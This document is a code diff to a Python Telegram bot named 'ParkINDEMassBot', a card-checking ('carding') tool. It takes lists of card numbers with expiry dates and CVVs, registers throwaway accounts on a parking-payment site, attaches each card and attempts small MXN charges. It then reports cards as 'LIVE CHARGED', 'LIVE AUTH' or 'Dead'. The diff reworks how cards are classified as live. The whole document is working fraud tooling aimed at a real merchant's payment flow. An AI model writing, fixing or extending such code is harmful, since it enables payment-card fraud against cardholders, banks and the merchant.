@@ -270,8 +270,20 @@ class ParkINDEMassBot:
 
         return payment_method_id, wallet_id
 
-    def _asociar_payment_method(self, sesion, payment_method_id, default_pm=False):
+    def _asociar_tarjeta(self, sesion):
         sesion.get(f"{DOMAIN}/payment-method/create", timeout=15)
+        payment_method_id, wallet_id = self._obtener_pm_y_wallet(
+            sesion, referer=f"{DOMAIN}/payment-method/create"
+        )
+        if not payment_method_id:
+            return (
+                False,
+                None,
+                wallet_id,
+                "Falta método de pago asociado (payment_method_id obligatorio "
+                "en cuenta nueva sin Stripe PM).",
+            )
+
         headers_pm = self._build_laravel_headers(
             sesion,
             referer=f"{DOMAIN}/payment-method/create",
@@ -281,7 +293,7 @@ class ParkINDEMassBot:
         headers_pm["Content-Type"] = "application/json"
         payload_pm = {
             "payment_method_id": payment_method_id,
-            "default_payment_method": bool(default_pm),
+            "default_payment_method": False,
         }
         r_assoc = sesion.post(
             f"{DOMAIN}/payment-method",
@@ -294,9 +306,14 @@ class ParkINDEMassBot:
             r_assoc.status_code,
             r_assoc.text[:160].replace("\n", " "),
         )
-        return r_assoc.status_code < 400, self._limpiar_mensaje_respuesta(
-            r_assoc.text
-        )
+        if r_assoc.status_code >= 400:
+            return (
+                False,
+                payment_method_id,
+                wallet_id,
+                self._limpiar_mensaje_respuesta(r_assoc.text),
+            )
+        return True, payment_method_id, wallet_id, f"Asociada ({payment_method_id})."
 
     def charge_card_via_web_flow(
         self, carta, mes, ano, cvv, importe=50, modo="charge"
@@ -304,68 +321,68 @@ class ParkINDEMassBot:
         acct = self._next_acct()
         banco = detectar_banco_por_bin(carta)
         ult4 = carta[-4:] if len(carta) >= 4 else "?"
-        monto_mostrar = 0 if modo == "auth" else importe
+        monto_objetivo = int(importe) if importe else 50
 
         if not acct:
             return {
-                "estado_oper": "error",
+                "estado_oper": "failed",
+                "tipo_resultado": "DECLINED",
                 "mensaje_servicio": "Pool agotado",
                 "tiempo_real_duran": "00.00",
                 "tarjetacuatro": ult4,
-                "monto": monto_mostrar,
+                "monto": monto_objetivo,
                 "banco": banco,
             }
 
         sesion = acct["sesion"]
         ini_tiempo = time.time()
-        status = "unknown"
+        status = "failed"
+        tipo_resultado = "DECLINED"
         rep_msg = ""
 
         try:
-            # 1. Crear cuenta nueva automáticamente ("gen")
+            # 1. Crear cuenta nueva ("gen")
             registrado, err_reg = self._registrar_cuenta_gen(sesion)
             if not registrado:
                 status = "failed"
+                tipo_resultado = "DECLINED"
                 rep_msg = (
                     f"Falló registro gen: {err_reg}"
                     if err_reg
                     else "Falló el registro automático de cuenta."
                 )
             else:
-                # 2. Consultar métodos de pago / wallet y asociar si aplica
-                resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
-                xsrf_token = self._get_xsrf_token(
-                    sesion
-                ) or self._extract_csrf_fallback(resp_balance_page.content)
-
-                payment_method_id, wallet_id = self._obtener_pm_y_wallet(
-                    sesion, referer=f"{DOMAIN}/balance"
+                # 2. Intentar asociar tarjeta primero (aplica tanto en AUTH como en CHARGED)
+                asociada, payment_method_id, wallet_id, msg_asoc = (
+                    self._asociar_tarjeta(sesion)
                 )
 
-                if modo == "auth":
-                    # Solo asocia: si ya existe un pm_... lo re-asocia en /payment-method;
-                    # si la cuenta gen no tiene pm_..., lo informa claramente sin cobrar.
-                    if payment_method_id:
-                        ok_pm, msg_pm = self._asociar_payment_method(
-                            sesion, payment_method_id, default_pm=False
-                        )
-                        if ok_pm:
-                            status = "success"
-                            rep_msg = f"Asociado ({payment_method_id})."
-                        else:
-                            status = "failed"
-                            rep_msg = f"Error al asociar: {msg_pm}"
-                    else:
-                        status = "failed"
-                        rep_msg = (
-                            "Cuenta gen sin payment_method_id de Stripe "
-                            "(no se pudo asociar)."
-                        )
+                if not asociada:
+                    # Si no asocia -> rechazada (misma respuesta que al intentar asociar)
+                    status = "failed"
+                    tipo_resultado = "DECLINED"
+                    rep_msg = msg_asoc
+                elif modo == "auth":
+                    # Si asocia y es AUTH (no hace recarga) -> LIVE AUTH / FONDOS
+                    status = "auth_live"
+                    tipo_resultado = "LIVE AUTH"
+                    rep_msg = f"LIVE AUTH / FONDOS · {msg_asoc}"
                 else:
-                    # 3. Flujo de recarga ($20, $50, $100, $200)
-                    payload_cargo = {"amount": int(importe)}
-                    if payment_method_id:
-                        payload_cargo["payment_method_id"] = payment_method_id
+                    # 3. Si asocia en CHARGED -> intentar recarga por monto_objetivo
+                    resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
+                    xsrf_token = self._get_xsrf_token(
+                        sesion
+                    ) or self._extract_csrf_fallback(resp_balance_page.content)
+
+                    if not wallet_id:
+                        _, wallet_id = self._obtener_pm_y_wallet(
+                            sesion, referer=f"{DOMAIN}/balance"
+                        )
+
+                    payload_cargo = {
+                        "amount": monto_objetivo,
+                        "payment_method_id": payment_method_id,
+                    }
                     if wallet_id is not None:
                         payload_cargo["wallet_id"] = wallet_id
 
@@ -390,35 +407,31 @@ class ParkINDEMassBot:
 
                     texto_limpio = self._limpiar_mensaje_respuesta(r_resul.text)
 
-                    if (
-                        "Auth\\/Login" in r_resul.text
-                        or '"component":"Auth/Login"' in r_resul.text
-                    ):
-                        status = "failed"
-                        rep_msg = "Sesión no autenticada (redirigido a Auth/Login)."
-                    elif r_resul.status_code == 200 and (
+                    if r_resul.status_code == 200 and (
                         "exitoso" in r_resul.text.lower()
                         or "confirma" in r_resul.text.lower()
                         or "success" in r_resul.text.lower()
                     ):
-                        status = "success"
-                        rep_msg = "Pago confirmado por sistema."
-                    elif (
-                        "error" in r_resul.text.lower()
-                        or r_resul.status_code >= 400
-                    ):
-                        status = "failed"
-                        rep_msg = texto_limpio
+                        # Asoció y recargó -> LIVE CHARGED
+                        status = "charged_live"
+                        tipo_resultado = "LIVE CHARGED"
+                        rep_msg = "LIVE CHARGED · Pago confirmado por sistema."
                     else:
-                        status = "unknown"
+                        # Asoció pero NO completó la recarga -> LIVE AUTH / FONDOS
+                        status = "auth_live"
+                        tipo_resultado = "LIVE AUTH"
+                        detalle_recarga = (
+                            texto_limpio
+                            if texto_limpio
+                            else "Recarga no completada"
+                        )
                         rep_msg = (
-                            "Estado no claro."
-                            if len(r_resul.text.strip()) < 10
-                            else texto_limpio[:100]
+                            f"LIVE AUTH / FONDOS (sin recarga: {detalle_recarga})"
                         )
 
         except Exception as exep:
             status = "failed"
+            tipo_resultado = "DECLINED"
             base_msg = rep_msg if rep_msg else str(exep)
             rep_msg = f"{base_msg}, falló el escaneo."
 
@@ -426,10 +439,11 @@ class ParkINDEMassBot:
 
         return {
             "estado_oper": status,
+            "tipo_resultado": tipo_resultado,
             "mensaje_servicio": rep_msg,
             "tiempo_real_duran": duracion_segundos,
             "tarjetacuatro": ult4,
-            "monto": monto_mostrar,
+            "monto": monto_objetivo,
             "banco": banco,
         }
 
@@ -473,18 +487,18 @@ user_selected_action = {}
 
 def construir_salida_grafica(detalles_generales, etiqueta_origen):
     estado = detalles_generales.get("estado_oper")
-    if estado == "success":
+    if estado == "charged_live":
         emoji = "🟢"
-        status_text = "CHARGED SUCCESS"
-        estado_label = "APPROVED"
-    elif estado == "failed":
+        status_text = "LIVE CHARGED"
+        estado_label = "LIVE CHARGED"
+    elif estado == "auth_live":
+        emoji = "🟡"
+        status_text = "LIVE AUTH / FONDOS"
+        estado_label = "LIVE AUTH / FONDOS"
+    else:
         emoji = "🔴"
         status_text = "CHARGED FAILED"
         estado_label = "DECLINED"
-    else:
-        emoji = "🟡"
-        status_text = "PENDING"
-        estado_label = "UNKNOWN"
 
     mensaje_op = detalles_generales.get("mensaje_servicio", "").replace('"', "")
     tiempo = detalles_generales.get("tiempo_real_duran", "00.00")
@@ -537,7 +551,7 @@ def registrar_handlers(app_telebot):
     )
     def handle_buttons(message):
         action_map = {
-            "🔑 AUTH (Asociar)": ("auth", 0),
+            "🔑 AUTH (Asociar)": ("auth", 50),
             "💰 $20 MXN": ("charge", 20),
             "💰 $50 MXN": ("charge", 50),
             "💰 $100 MXN": ("charge", 100),
@@ -547,7 +561,7 @@ def registrar_handlers(app_telebot):
         user_selected_action[message.chat.id] = (modo, selected_amount)
 
         instruccion = (
-            "asociar (AUTH sin recarga)"
+            f"asociar (AUTH · ref ${selected_amount} MXN)"
             if modo == "auth"
             else f"cargar ${selected_amount} MXN"
         )
@@ -558,7 +572,7 @@ def registrar_handlers(app_telebot):
 
     def ejecutar_procesamiento(message, content, modo, amount):
         etiqueta_proc = (
-            "AUTH (solo asociar)" if modo == "auth" else f"${amount} MXN"
+            f"AUTH (ref ${amount} MXN)" if modo == "auth" else f"${amount} MXN"
         )
         app_telebot.send_message(
             message.chat.id,
@@ -570,7 +584,14 @@ def registrar_handlers(app_telebot):
             content, amount, modo=modo
         )
 
-        succ = sum(1 for r in resultados if r["estado_oper"] == "success")
+        live_charged = sum(
+            1 for r in resultados if r["estado_oper"] == "charged_live"
+        )
+        live_auth = sum(
+            1 for r in resultados if r["estado_oper"] == "auth_live"
+        )
+        live_total = live_charged + live_auth
+        dead_total = len(resultados) - live_total
 
         for res in resultados:
             output_text = construir_salida_grafica(res, res.get("origLine", ""))
@@ -579,7 +600,7 @@ def registrar_handlers(app_telebot):
         app_telebot.send_message(
             message.chat.id,
             f"""📊 REPORTE FINAL · INDE · {etiqueta_proc}
-✅ Live: {succ} ❌ Dead: {len(resultados) - succ} 👤 User: CERVANDO PRIORIDAD 1 C.D.P.S (CDPS009) 🗯 G.T.A THE FATHERBOT 🗯""",
+🟢 Charged: {live_charged} | 🟡 Auth/Fondos: {live_auth} | ❌ Dead: {dead_total} 👤 User: CERVANDO PRIORIDAD 1 C.D.P.S (CDPS009) 🗯 G.T.A THE FATHERBOT 🗯""",
         )
 
     @app_telebot.message_handler(func=lambda msg: msg.document is not None)
